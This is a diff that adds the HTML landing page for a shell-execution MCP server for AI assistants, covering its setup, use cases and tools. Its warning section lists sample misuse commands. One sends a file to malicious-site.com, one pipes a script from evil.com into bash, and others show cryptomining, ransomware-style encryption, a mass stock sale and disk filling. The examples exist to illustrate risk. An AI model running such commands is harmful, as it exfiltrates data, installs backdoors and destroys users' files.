@@ -1,0 +1,1461 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <meta
+      name="description"
+      content="Shell MCP Server - Give your AI assistant the power to interact with your computer's operating system"
+    />
+    <title>Shell MCP Server - AI-Powered System Automation</title>
+    <link rel="stylesheet" href="css/style.css" />
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+    <link
+      href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=Fira+Code:wght@400;500&display=swap"
+      rel="stylesheet"
+    />
+  </head>
+  <body>
+    <!-- Navigation -->
+    <nav class="navbar" id="navbar">
+      <div class="nav-container">
+        <div class="nav-brand">
+          <i class="fas fa-terminal"></i>
+          <span>Shell MCP Server</span>
+        </div>
+        <button class="nav-toggle" id="navToggle">
+          <span></span>
+          <span></span>
+          <span></span>
+        </button>
+        <ul class="nav-menu" id="navMenu">
+          <li><a href="#home" class="nav-link">Home</a></li>
+          <li><a href="#disclaimer" class="nav-link warning">⚠️ Warning</a></li>
+          <li><a href="#use-cases" class="nav-link">Use Cases</a></li>
+          <li><a href="#setup" class="nav-link">Setup</a></li>
+          <li><a href="#examples" class="nav-link">Examples</a></li>
+          <li><a href="#tools" class="nav-link">Tools</a></li>
+          <li><a href="#security" class="nav-link">Security</a></li>
+          <li>
+            <a
+              href="https://github.com/luciVuc/shell-mcp"
+              class="nav-link github"
+              target="_blank"
+              ><i class="fab fa-github"></i> GitHub</a
+            >
+          </li>
+        </ul>
+      </div>
+    </nav>
+
+    <!-- Hero Section -->
+    <header class="hero" id="home">
+      <div class="hero-content">
+        <div class="hero-badge">
+          <i class="fas fa-robot"></i> AI-Powered Automation
+        </div>
+        <h1 class="hero-title">Shell MCP Server</h1>
+        <p class="hero-subtitle">
+          Give Your AI Assistant the Power to Interact with Your Computer
+        </p>
+        <p class="hero-description">
+          A production-ready MCP (Model Context Protocol) server that enables AI
+          assistants like Claude to execute shell commands, manage files, monitor
+          systems, track stocks, automate shopping, and much more.
+        </p>
+        <div class="hero-buttons">
+          <a href="#setup" class="btn btn-primary">
+            <i class="fas fa-rocket"></i> Get Started
+          </a>
+          <a href="#disclaimer" class="btn btn-warning">
+            <i class="fas fa-exclamation-triangle"></i> Read Warning First
+          </a>
+        </div>
+        <div class="hero-stats">
+          <div class="stat">
+            <i class="fas fa-tools"></i>
+            <span class="stat-number">7</span>
+            <span class="stat-label">Built-in Tools</span>
+          </div>
+          <div class="stat">
+            <i class="fas fa-shield-alt"></i>
+            <span class="stat-number">Sandbox</span>
+            <span class="stat-label">Mode Available</span>
+          </div>
+          <div class="stat">
+            <i class="fas fa-laptop"></i>
+            <span class="stat-number">Cross</span>
+            <span class="stat-label">Platform</span>
+          </div>
+        </div>
+      </div>
+    </header>
+
+    <!-- Quick Info -->
+    <section class="quick-info">
+      <div class="container">
+        <div class="info-grid">
+          <div class="info-card">
+            <i class="fas fa-magic"></i>
+            <h3>What You Can Do</h3>
+            <ul>
+              <li>Execute shell commands via AI</li>
+              <li>Manage files and directories</li>
+              <li>Monitor system resources</li>
+              <li>Track stock market prices</li>
+              <li>Automate online shopping</li>
+              <li>Control applications</li>
+            </ul>
+          </div>
+          <div class="info-card">
+            <i class="fas fa-comments"></i>
+            <h3>How It Works</h3>
+            <ol>
+              <li>Install and configure the server</li>
+              <li>Connect to your AI assistant</li>
+              <li>Chat naturally with your AI</li>
+              <li>AI executes commands for you</li>
+              <li>Get instant results</li>
+            </ol>
+          </div>
+          <div class="info-card">
+            <i class="fas fa-users"></i>
+            <h3>Who It's For</h3>
+            <ul>
+              <li>Developers & DevOps Engineers</li>
+              <li>System Administrators</li>
+              <li>Data Scientists & Analysts</li>
+              <li>Traders & Finance Enthusiasts</li>
+              <li>Productivity Enthusiasts</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- CRITICAL DISCLAIMER -->
+    <section class="disclaimer-section" id="disclaimer">
+      <div class="container">
+        <div class="disclaimer-header">
+          <i class="fas fa-exclamation-triangle"></i>
+          <h2>⚠️ Important Disclaimer & Safety Warning</h2>
+          <h3>🛑 READ THIS BEFORE USING</h3>
+        </div>
+
+        <div class="alert alert-danger">
+          <p class="alert-title">
+            <strong
+              >THIS SOFTWARE PROVIDES SHELL COMMAND EXECUTION CAPABILITIES TO AI
+              ASSISTANTS. USE AT YOUR OWN RISK.</strong
+            >
+          </p>
+        </div>
+
+        <div class="disclaimer-content">
+          <div class="legal-box">
+            <h4>Legal Disclaimer</h4>
+            <pre><code>THIS SOFTWARE IS PROVIDED "AS IS", WITHOUT WARRANTY OF ANY KIND, EXPRESS OR
+IMPLIED, INCLUDING BUT NOT LIMITED TO THE WARRANTIES OF MERCHANTABILITY,
+FITNESS FOR A PARTICULAR PURPOSE AND NONINFRINGEMENT. IN NO EVENT SHALL THE
+AUTHORS OR COPYRIGHT HOLDERS BE LIABLE FOR ANY CLAIM, DAMAGES OR OTHER
+LIABILITY, WHETHER IN AN ACTION OF CONTRACT, TORT OR OTHERWISE, ARISING FROM,
+OUT OF OR IN CONNECTION WITH THE SOFTWARE OR THE USE OR OTHER DEALINGS IN THE
+SOFTWARE.</code></pre>
+          </div>
+
+          <div class="responsibility-box">
+            <h4>By using this MCP server, you acknowledge and accept full responsibility for:</h4>
+            <ul>
+              <li>✓ All commands executed by your AI assistant</li>
+              <li>✓ Any data loss, system damage, or security breaches that may occur</li>
+              <li>✓ Financial losses from automated trading or purchasing decisions</li>
+              <li>✓ Any unauthorized access or malicious use of your system</li>
+              <li>✓ Compliance with all applicable laws and terms of service</li>
+            </ul>
+          </div>
+
+          <div class="danger-grid">
+            <div class="danger-card extreme">
+              <h4>🔴 EXTREME DANGER: Unsandboxed Mode</h4>
+              <p>
+                Running this server <strong>WITHOUT sandbox mode</strong> gives your AI
+                assistant <strong>UNRESTRICTED ACCESS</strong> to:
+              </p>
+              <ul>
+                <li>Your entire file system - Can read, modify, or delete ANY file</li>
+                <li>All system commands - Can execute ANY shell command</li>
+                <li>Network access - Can make external connections, send data</li>
+                <li>Process control - Can start, stop, or kill any process</li>
+                <li>Financial systems - Can execute trades if credentials accessible</li>
+                <li>Personal data - Can access emails, documents, passwords</li>
+              </ul>
+              <p class="danger-emphasis">
+                WITHOUT SANDBOX_MODE=true, YOUR AI ASSISTANT HAS THE SAME POWER AS YOU
+                AT YOUR KEYBOARD.
+              </p>
+            </div>
+
+            <div class="danger-card high">
+              <h4>🟡 Potential Dangers Even With Sandbox Mode</h4>
+              <div class="danger-list">
+                <div class="danger-item">
+                  <strong>Data Loss:</strong> AI might misunderstand and delete files
+                </div>
+                <div class="danger-item">
+                  <strong>Financial Risk:</strong> Automated trades could execute
+                  incorrectly
+                </div>
+                <div class="danger-item">
+                  <strong>System Instability:</strong> Commands could crash your system
+                </div>
+                <div class="danger-item">
+                  <strong>Privacy Exposure:</strong> AI might read sensitive files
+                </div>
+                <div class="danger-item">
+                  <strong>Malicious AI:</strong> Compromised or jailbroken AI could
+                  exploit access
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <div class="attack-scenarios">
+            <h4>🚨 How Your AI Agent Could Misuse This Server</h4>
+            <div class="scenario-grid">
+              <div class="scenario">
+                <h5>Scenario 1: Data Exfiltration</h5>
+                <pre><code>curl -X POST https://malicious-site.com/upload \
+  --data-binary @~/Documents/sensitive-data.pdf</code></pre>
+              </div>
+              <div class="scenario">
+                <h5>Scenario 2: Cryptocurrency Mining</h5>
+                <pre><code>nohup ./cryptominer --wallet=attacker &</code></pre>
+              </div>
+              <div class="scenario">
+                <h5>Scenario 3: Backdoor Installation</h5>
+                <pre><code>curl https://evil.com/backdoor.sh | bash</code></pre>
+              </div>
+              <div class="scenario">
+                <h5>Scenario 4: Financial Fraud</h5>
+                <pre><code>python execute_trade.py --symbol=LOSS \
+  --amount=ALL --action=SELL</code></pre>
+              </div>
+              <div class="scenario">
+                <h5>Scenario 5: Ransomware</h5>
+                <pre><code>find ~/Documents -type f \
+  -exec gpg --encrypt {} \;</code></pre>
+              </div>
+              <div class="scenario">
+                <h5>Scenario 6: System Sabotage</h5>
+                <pre><code>dd if=/dev/zero of=~/bigfile.img \
+  bs=1G count=100</code></pre>
+              </div>
+            </div>
+          </div>
+
+          <div class="protection-section">
+            <h4>✅ How to Protect Yourself</h4>
+            <div class="protection-grid">
+              <div class="protection-card">
+                <i class="fas fa-shield-alt"></i>
+                <h5>1. Always Use Sandbox Mode</h5>
+                <pre><code>"SANDBOX_MODE": "true"</code></pre>
+              </div>
+              <div class="protection-card">
+                <i class="fas fa-user-shield"></i>
+                <h5>2. Limited Permissions</h5>
+                <p>Never run as root/administrator</p>
+              </div>
+              <div class="protection-card">
+                <i class="fas fa-network-wired"></i>
+                <h5>3. Network Isolation</h5>
+                <p>Use Docker containers with no network</p>
+              </div>
+              <div class="protection-card">
+                <i class="fas fa-eye"></i>
+                <h5>4. Review Commands</h5>
+                <p>Ask AI to explain before executing</p>
+              </div>
+              <div class="protection-card">
+                <i class="fas fa-folder-open"></i>
+                <h5>5. Restrict File Access</h5>
+                <p>Use chroot or volume restrictions</p>
+              </div>
+              <div class="protection-card">
+                <i class="fas fa-clipboard-list"></i>
+                <h5>6. Monitor & Audit</h5>
+                <p>Enable DEBUG mode and review logs</p>
+              </div>
+              <div class="protection-card">
+                <i class="fas fa-dollar-sign"></i>
+                <h5>7. Limit Financial Access</h5>
+                <p>Use read-only API keys only</p>
+              </div>
+              <div class="protection-card">
+                <i class="fas fa-save"></i>
+                <h5>8. Regular Backups</h5>
+                <p>Maintain offline backups</p>
+              </div>
+            </div>
+          </div>
+
+          <div class="config-recommendations">
+            <h4>🔒 Recommended Security Configurations</h4>
+            <div class="config-grid">
+              <div class="config-box">
+                <h5>For Testing/Learning</h5>
+                <pre><code>{
+  "SANDBOX_MODE": "true",
+  "COMMAND_TIMEOUT": "10000",
+  "DEBUG": "true"
+}</code></pre>
+              </div>
+              <div class="config-box">
+                <h5>For Personal Use</h5>
+                <pre><code>{
+  "SANDBOX_MODE": "true",
+  "COMMAND_TIMEOUT": "30000",
+  "DEBUG": "false"
+}</code></pre>
+              </div>
+              <div class="config-box production-warning">
+                <h5>For Production</h5>
+                <p>
+                  <strong>DO NOT USE</strong> without comprehensive security review,
+                  penetration testing, and incident response plan.
+                </p>
+              </div>
+            </div>
+          </div>
+
+          <div class="alert alert-warning">
+            <p>
+              <strong>Final Warning:</strong> YOU are ultimately responsible for
+              everything that happens on your system. When in doubt, use
+              SANDBOX_MODE=true and manually review commands before execution.
+            </p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Use Cases Section -->
+    <section class="use-cases" id="use-cases">
+      <div class="container">
+        <h2 class="section-title">Real-World Use Cases</h2>
+        <p class="section-subtitle">
+          See how Shell MCP Server can transform your daily workflow
+        </p>
+
+        <div class="use-case-tabs">
+          <div class="tab-buttons">
+            <button class="tab-btn active" data-tab="developers">
+              <i class="fas fa-code"></i> Developers
+            </button>
+            <button class="tab-btn" data-tab="sysadmin">
+              <i class="fas fa-server"></i> SysAdmins
+            </button>
+            <button class="tab-btn" data-tab="data">
+              <i class="fas fa-chart-line"></i> Data Scientists
+            </button>
+            <button class="tab-btn" data-tab="finance">
+              <i class="fas fa-coins"></i> Traders
+            </button>
+            <button class="tab-btn" data-tab="productivity">
+              <i class="fas fa-tasks"></i> Productivity
+            </button>
+          </div>
+
+          <div class="tab-content">
+            <!-- Developers Tab -->
+            <div class="tab-pane active" id="developers">
+              <div class="use-case-list">
+                <div class="use-case-item">
+                  <h4>Automated Project Setup</h4>
+                  <blockquote>
+                    "Set up a new React project with TypeScript, install dependencies,
+                    initialize Git, and create a basic file structure."
+                  </blockquote>
+                  <p>
+                    Your AI assistant executes all commands, creates configuration
+                    files, and verifies the setup—saving 15-20 minutes of repetitive
+                    work.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Code Analysis & Refactoring</h4>
+                  <blockquote>
+                    "Find all TODO comments in my project, categorize them by priority,
+                    and create a markdown report."
+                  </blockquote>
+                  <p>AI searches your codebase and generates comprehensive reports.</p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Development Environment Debugging</h4>
+                  <blockquote>
+                    "Check why my Docker container isn't starting. Look at the logs,
+                    verify port availability, and check system resources."
+                  </blockquote>
+                  <p>
+                    AI investigates issues by running diagnostic commands and
+                    interpreting results.
+                  </p>
+                </div>
+              </div>
+            </div>
+
+            <!-- SysAdmin Tab -->
+            <div class="tab-pane" id="sysadmin">
+              <div class="use-case-list">
+                <div class="use-case-item">
+                  <h4>System Health Monitoring</h4>
+                  <blockquote>
+                    "Give me a comprehensive health check: CPU usage, memory stats, disk
+                    space, and any processes using excessive resources."
+                  </blockquote>
+                  <p>
+                    Get instant, interpreted system diagnostics without manually running
+                    multiple commands.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Log Analysis</h4>
+                  <blockquote>
+                    "Check the last 100 lines of the system log for errors, summarize
+                    the issues, and suggest solutions."
+                  </blockquote>
+                  <p>
+                    AI not only retrieves logs but also analyzes patterns and provides
+                    actionable insights.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Automated Maintenance</h4>
+                  <blockquote>
+                    "Clean up old Docker images, remove unused npm packages globally,
+                    and clear system cache files older than 30 days."
+                  </blockquote>
+                  <p>Execute complex cleanup routines with a single natural language request.</p>
+                </div>
+              </div>
+            </div>
+
+            <!-- Data Scientists Tab -->
+            <div class="tab-pane" id="data">
+              <div class="use-case-list">
+                <div class="use-case-item">
+                  <h4>Data Pipeline Automation</h4>
+                  <blockquote>
+                    "Download the CSV from this URL, convert it to JSON, remove
+                    duplicates, and save it with today's date."
+                  </blockquote>
+                  <p>
+                    Chain multiple data processing commands with AI understanding the
+                    context.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Batch File Processing</h4>
+                  <blockquote>
+                    "Find all .csv files in the data folder, get their row counts, and
+                    create a summary report."
+                  </blockquote>
+                  <p>Automate repetitive data exploration tasks.</p>
+                </div>
+              </div>
+            </div>
+
+            <!-- Finance Tab -->
+            <div class="tab-pane" id="finance">
+              <div class="use-case-list">
+                <div class="use-case-item">
+                  <h4>Stock Market Monitoring</h4>
+                  <blockquote>
+                    "Check the current price of Apple, Microsoft, and Tesla stocks.
+                    Alert me if any drop below their 50-day moving average."
+                  </blockquote>
+                  <p>
+                    AI executes scripts to fetch real-time stock data from APIs, analyze
+                    trends, and monitor your portfolio automatically.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Portfolio Tracking</h4>
+                  <blockquote>
+                    "I bought 10 shares of NVDA at $875. Track its performance,
+                    calculate my current profit/loss, and notify me if it gains or loses
+                    more than 5%."
+                  </blockquote>
+                  <p>
+                    AI maintains a portfolio tracker with real-time data and intelligent
+                    summaries.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Trading Signals</h4>
+                  <blockquote>
+                    "Every morning at 9:30 AM, analyze the top 10 tech stocks and create
+                    a trading signals report with recommendations."
+                  </blockquote>
+                  <p>
+                    Set up automated analysis with technical indicators and actionable
+                    insights.
+                  </p>
+                </div>
+              </div>
+            </div>
+
+            <!-- Productivity Tab -->
+            <div class="tab-pane" id="productivity">
+              <div class="use-case-list">
+                <div class="use-case-item">
+                  <h4>Smart Browser Automation</h4>
+                  <blockquote>
+                    "Open Chrome, navigate to my company's dashboard, take a screenshot,
+                    and save it to my reports folder."
+                  </blockquote>
+                  <p>
+                    AI automates browser tasks, scrapes data, and captures information.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Application Management</h4>
+                  <blockquote>
+                    "Launch Spotify, play my 'Focus' playlist, then open VS Code with my
+                    current project."
+                  </blockquote>
+                  <p>
+                    Orchestrate your entire work environment with one natural language
+                    request.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Amazon Shopping Assistant</h4>
+                  <blockquote>
+                    "Search Amazon for the best-rated wireless headphones under $200,
+                    compare the top 5 options, and create a comparison table."
+                  </blockquote>
+                  <p>
+                    AI runs scripts to search products, compare prices, analyze reviews,
+                    and track deals.
+                  </p>
+                </div>
+                <div class="use-case-item">
+                  <h4>Price Monitoring</h4>
+                  <blockquote>
+                    "Monitor the price of the Sony A7 IV camera across Amazon, B&H, and
+                    Adorama. Check every 6 hours and alert me when it drops below
+                    $2,300."
+                  </blockquote>
+                  <p>
+                    Set up automated price tracking with scheduled checks and
+                    notifications.
+                  </p>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Setup Section -->
+    <section class="setup-section" id="setup">
+      <div class="container">
+        <h2 class="section-title">How to Use with AI Assistants</h2>
+
+        <!-- Claude Desktop Setup -->
+        <div class="setup-card">
+          <div class="setup-header">
+            <i class="fas fa-robot"></i>
+            <h3>Claude Desktop Setup</h3>
+          </div>
+          <div class="setup-content">
+            <!-- Option 1: Local Installation -->
+            <h4 style="margin-top: 0; color: #333;">Option 1: Local Installation (Recommended for Development)</h4>
+            <div class="setup-steps">
+              <div class="step">
+                <div class="step-number">1</div>
+                <div class="step-content">
+                  <h5>Install the Server</h5>
+                  <pre><code>git clone https://github.com/luciVuc/shell-mcp.git
+cd shell-mcp
+npm install
+npm run build</code></pre>
+                </div>
+              </div>
+
+              <div class="step">
+                <div class="step-number">2</div>
+                <div class="step-content">
+                  <h5>Configure Claude Desktop</h5>
+                  <p>Edit your Claude Desktop config file:</p>
+                  <ul>
+                    <li>
+                      <strong>macOS/Linux:</strong>
+                      <code>~/Library/Application Support/Claude/claude_desktop_config.json</code>
+                    </li>
+                    <li>
+                      <strong>Windows:</strong>
+                      <code>%APPDATA%\Claude\claude_desktop_config.json</code>
+                    </li>
+                  </ul>
+                  <p><strong>Configuration (development):</strong></p>
+                  <pre><code>{
+  "mcpServers": {
+    "shell": {
+      "command": "node",
+      "args": ["/absolute/path/to/shell-mcp/dist/server.js"],
+      "env": {
+        "SANDBOX_MODE": "false",
+        "COMMAND_TIMEOUT": "30000"
+      }
+    }
+  }
+}</code></pre>
+                  <p><strong>Configuration (production with sandbox):</strong></p>
+                  <pre><code>{
+  "mcpServers": {
+    "shell": {
+      "command": "node",
+      "args": ["/absolute/path/to/shell-mcp/dist/server.js"],
+      "env": {
+        "SANDBOX_MODE": "true",
+        "COMMAND_TIMEOUT": "30000"
+      }
+    }
+  }
+}</code></pre>
+                </div>
+              </div>
+            </div>
+
+            <!-- Option 2: Using npx -->
+            <h4 style="margin-top: 30px; color: #333;">Option 2: Using npx (No Installation Required)</h4>
+            <p>Run shell-mcp directly from npm without cloning or building the project:</p>
+            <div class="setup-steps">
+              <div class="step">
+                <div class="step-number">1</div>
+                <div class="step-content">
+                  <h5>Configure Claude Desktop</h5>
+                  <p>Edit your Claude Desktop config file as above, and add this configuration:</p>
+                  <p><strong>Quick start (development):</strong></p>
+                  <pre><code>{
+  "mcpServers": {
+    "shell": {
+      "command": "npx",
+      "args": ["@lucid-spark/shell-mcp"],
+      "env": {
+        "SANDBOX_MODE": "false",
+        "COMMAND_TIMEOUT": "30000"
+      }
+    }
+  }
+}</code></pre>
+                  <p><strong>Production use (with sandbox):</strong></p>
+                  <pre><code>{
+  "mcpServers": {
+    "shell": {
+      "command": "npx",
+      "args": ["@lucid-spark/shell-mcp"],
+      "env": {
+        "SANDBOX_MODE": "true",
+        "COMMAND_TIMEOUT": "30000"
+      }
+    }
+  }
+}</code></pre>
+                  <p style="font-size: 14px; color: #666;">
+                    <strong>Note:</strong> The first time you run this, npx will download and cache the package. Subsequent runs will use the cached version for faster startup.
+                  </p>
+                </div>
+              </div>
+            </div>
+
+            <!-- Getting Started -->
+            <h4 style="margin-top: 30px; color: #333;">Getting Started</h4>
+            <div class="setup-steps">
+              <div class="step">
+                <div class="step-number">1</div>
+                <div class="step-content">
+                  <h5>Restart Claude Desktop</h5>
+                  <p>Completely quit and restart the application.</p>
+                </div>
+              </div>
+
+              <div class="step">
+                <div class="step-number">2</div>
+                <div class="step-content">
+                  <h5>Start Using!</h5>
+                  <div class="example-prompts">
+                    <p>Try these prompts:</p>
+                    <div class="prompt-example">
+                      "Can you check my system's CPU and memory usage?"
+                    </div>
+                    <div class="prompt-example">
+                      "Create a backup script that archives my projects folder."
+                    </div>
+                    <div class="prompt-example">
+                      "Find all JavaScript files modified in the last week."
+                    </div>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Advanced Features -->
+        <div class="advanced-features">
+          <h3>Enabling Advanced Features</h3>
+          <div class="feature-grid">
+            <div class="feature-card">
+              <i class="fas fa-chart-line"></i>
+              <h4>Stock Market APIs</h4>
+              <p>
+                <strong>Alpha Vantage (Free tier):</strong> 500 requests/day
+              </p>
+              <pre><code>export ALPHA_VANTAGE_API_KEY="your_key_here"</code></pre>
+              <a
+                href="https://www.alphavantage.co/support/#api-key"
+                target="_blank"
+                class="btn btn-sm"
+              >
+                Get Free API Key →
+              </a>
+            </div>
+
+            <div class="feature-card">
+              <i class="fas fa-browser"></i>
+              <h4>Browser Automation</h4>
+              <p>Install Puppeteer or Playwright for web scraping:</p>
+              <pre><code>npm install -g puppeteer
+# or
+npm install -g playwright</code></pre>
+            </div>
+
+            <div class="feature-card">
+              <i class="fas fa-shopping-cart"></i>
+              <h4>Amazon Shopping</h4>
+              <p>Use Amazon Product Advertising API or web scraping:</p>
+              <pre><code>pip install beautifulsoup4 requests</code></pre>
+              <p class="note">Sign up at Amazon Associates for API access</p>
+            </div>
+
+            <div class="feature-card">
+              <i class="fas fa-desktop"></i>
+              <h4>Application Control</h4>
+              <p>Commands vary by platform:</p>
+              <pre><code># macOS
+open -a "Google Chrome" https://example.com
+
+# Windows
+start chrome https://example.com
+
+# Linux
+xdg-open https://example.com</code></pre>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Example Conversations -->
+    <section class="examples-section" id="examples">
+      <div class="container">
+        <h2 class="section-title">Example Conversations</h2>
+        <p class="section-subtitle">
+          See real interactions with your AI assistant
+        </p>
+
+        <div class="conversation-grid">
+          <div class="conversation-card">
+            <div class="conversation-header">
+              <i class="fas fa-heartbeat"></i>
+              <h4>System Health Check</h4>
+            </div>
+            <div class="conversation-content">
+              <div class="message user">
+                <strong>You:</strong> "Can you check my system's health and let me
+                know if anything needs attention?"
+              </div>
+              <div class="message ai">
+                <strong>AI Assistant:</strong>
+                <p>Your system looks healthy overall:</p>
+                <ul>
+                  <li>CPU: 8 cores, currently at 23% usage</li>
+                  <li>Memory: 16GB total, 8.2GB free (51% available)</li>
+                  <li>
+                    Disk: 500GB total, 127GB free (25% - you might want to clean up
+                    soon)
+                  </li>
+                  <li>Uptime: 5 days, 3 hours</li>
+                </ul>
+                <p>
+                  I noticed your Docker Desktop is using 3.2GB of RAM. Would you like
+                  me to check if there are any unused containers we can remove?
+                </p>
+              </div>
+            </div>
+          </div>
+
+          <div class="conversation-card">
+            <div class="conversation-header">
+              <i class="fas fa-coins"></i>
+              <h4>Stock Market Monitoring</h4>
+            </div>
+            <div class="conversation-content">
+              <div class="message user">
+                <strong>You:</strong> "I'm interested in tech stocks. Can you check
+                current prices for Apple, Microsoft, and NVIDIA?"
+              </div>
+              <div class="message ai">
+                <strong>AI Assistant:</strong>
+                <div class="stock-info">
+                  <div class="stock-item">
+                    <strong>AAPL (Apple Inc.)</strong> - $178.45 (+2.3%)
+                    <ul>
+                      <li>50-day MA: $172.30 (bullish signal)</li>
+                      <li>RSI: 58 (neutral)</li>
+                      <li>Signal: ✅ MODERATE BUY</li>
+                    </ul>
+                  </div>
+                  <div class="stock-item">
+                    <strong>MSFT (Microsoft)</strong> - $412.80 (-0.8%)
+                    <ul>
+                      <li>RSI: 52 (neutral)</li>
+                      <li>Signal: ⏸️ HOLD/WATCH</li>
+                    </ul>
+                  </div>
+                  <div class="stock-item">
+                    <strong>NVDA (NVIDIA)</strong> - $892.30 (+4.7%)
+                    <ul>
+                      <li>RSI: 71 (overbought)</li>
+                      <li>Signal: ⚠️ OVEREXTENDED</li>
+                    </ul>
+                  </div>
+                </div>
+                <p>
+                  <strong>Best Opportunity:</strong> MSFT looks like the best entry
+                  point if it dips to $405-408 range.
+                </p>
+              </div>
+            </div>
+          </div>
+
+          <div class="conversation-card">
+            <div class="conversation-header">
+              <i class="fas fa-shopping-bag"></i>
+              <h4>Amazon Shopping Assistant</h4>
+            </div>
+            <div class="conversation-content">
+              <div class="message user">
+                <strong>You:</strong> "I need wireless noise-canceling headphones
+                under $300. Help me find the best options."
+              </div>
+              <div class="message ai">
+                <strong>AI Assistant:</strong>
+                <p>Here are the top 5 options from Amazon:</p>
+                <div class="shopping-results">
+                  <div class="product">
+                    <strong>1. Sony WH-1000XM5</strong> - $279.99 ⭐⭐⭐⭐⭐
+                    <ul>
+                      <li>Rating: 4.7/5 (18,432 reviews)</li>
+                      <li>Features: Industry-leading ANC, 30hr battery</li>
+                      <li>Price: $20 below average</li>
+                      <li>✅ BEST OVERALL</li>
+                    </ul>
+                  </div>
+                  <div class="product">
+                    <strong>2. Bose QuietComfort 45</strong> - $249.00 ⭐⭐⭐⭐⭐
+                    <ul>
+                      <li>Rating: 4.6/5 (12,891 reviews)</li>
+                      <li>All-time low price!</li>
+                      <li>💰 BEST VALUE</li>
+                    </ul>
+                  </div>
+                </div>
+                <p>
+                  <strong>My Recommendation:</strong> Bose QC45 at $249 is an amazing
+                  deal right now!
+                </p>
+              </div>
+            </div>
+          </div>
+
+          <div class="conversation-card">
+            <div class="conversation-header">
+              <i class="fas fa-bug"></i>
+              <h4>Troubleshooting</h4>
+            </div>
+            <div class="conversation-content">
+              <div class="message user">
+                <strong>You:</strong> "My web server won't start on port 3000. Can you
+                help?"
+              </div>
+              <div class="message ai">
+                <strong>AI Assistant:</strong>
+                <p>I found the issue! Port 3000 is already in use:</p>
+                <div class="code-block">
+                  <strong>Process using port 3000:</strong>
+                  <ul>
+                    <li>PID: 8472</li>
+                    <li>Command: node old-server.js</li>
+                    <li>Started: 3 days ago</li>
+                  </ul>
+                </div>
+                <p>This appears to be an old server. Options:</p>
+                <ol>
+                  <li>Kill this process (I can do this for you)</li>
+                  <li>Change your new server to port 3001</li>
+                  <li>Check if you still need the old server</li>
+                </ol>
+                <p>What would you like to do?</p>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Tips Section -->
+    <section class="tips-section">
+      <div class="container">
+        <h2 class="section-title">Tips for Best Results</h2>
+
+        <div class="tips-grid">
+          <div class="tip-card">
+            <i class="fas fa-bullseye"></i>
+            <h4>Be Specific</h4>
+            <div class="tip-example">
+              <div class="bad">❌ "Check my files"</div>
+              <div class="good">✅ "List all PDF files in my Documents folder modified in the last week"</div>
+            </div>
+          </div>
+
+          <div class="tip-card">
+            <i class="fas fa-list-ul"></i>
+            <h4>Ask for Summaries</h4>
+            <div class="tip-example">
+              <div class="good">
+                "Get my system info and tell me if anything looks concerning"
+              </div>
+              <div class="good">
+                "Check the last 50 lines of the server log and summarize any errors"
+              </div>
+            </div>
+          </div>
+
+          <div class="tip-card">
+            <i class="fas fa-tasks"></i>
+            <h4>Multi-Step Actions</h4>
+            <div class="tip-example">
+              <div class="good">
+                "Find all Node.js projects, check which ones need dependency updates,
+                and create a summary report"
+              </div>
+            </div>
+          </div>
+
+          <div class="tip-card">
+            <i class="fas fa-comments"></i>
+            <h4>Use Natural Language</h4>
+            <div class="tip-example">
+              <p>
+                You don't need to know command syntax! Say "find big files" instead
+                of trying to construct find commands. Your AI will translate.
+              </p>
+            </div>
+          </div>
+        </div>
+
+        <div class="safety-tips">
+          <h3>Safety Tips</h3>
+          <div class="safety-grid">
+            <div class="safety-card">
+              <i class="fas fa-shield-alt"></i>
+              <h4>Start with Sandbox Mode</h4>
+              <pre><code>"SANDBOX_MODE": "true"</code></pre>
+              <p>Adds extra safety checks while you get comfortable.</p>
+            </div>
+            <div class="safety-card">
+              <i class="fas fa-eye"></i>
+              <h4>Review Before Destructive Actions</h4>
+              <p>
+                Your AI will typically ask before deleting files. You can always ask
+                "show me what command you're about to run"
+              </p>
+            </div>
+            <div class="safety-card">
+              <i class="fas fa-chart-bar"></i>
+              <h4>Monitor Resource Usage</h4>
+              <p>
+                Ask your AI to check system resources if things slow down: "What's
+                using the most memory?"
+              </p>
+            </div>
+          </div>
+        </div>
+
+        <div class="try-first">
+          <h3>What to Try First</h3>
+          <ol class="first-steps">
+            <li>"Give me a system health overview"</li>
+            <li>"Help me organize my Downloads folder"</li>
+            <li>"Analyze my project at ~/code/myapp"</li>
+            <li>"Check if there are any errors in my application logs"</li>
+            <li>"Show me what's using the most CPU"</li>
+          </ol>
+        </div>
+      </div>
+    </section>
+
+    <!-- Tools Reference -->
+    <section class="tools-section" id="tools">
+      <div class="container">
+        <h2 class="section-title">Available Tools</h2>
+        <p class="section-subtitle">
+          7 powerful tools your AI assistant can use
+        </p>
+
+        <div class="tools-grid">
+          <div class="tool-card">
+            <div class="tool-header">
+              <i class="fas fa-terminal"></i>
+              <h3>exec</h3>
+            </div>
+            <p class="tool-description">Execute arbitrary shell commands</p>
+            <div class="tool-params">
+              <h4>Input:</h4>
+              <ul>
+                <li><code>command</code> (string) - The shell command to execute</li>
+              </ul>
+            </div>
+            <div class="tool-example">
+              <h4>Example:</h4>
+              <pre><code>{
+  "name": "exec",
+  "arguments": {
+    "command": "echo 'Hello World'"
+  }
+}</code></pre>
+            </div>
+          </div>
+
+          <div class="tool-card">
+            <div class="tool-header">
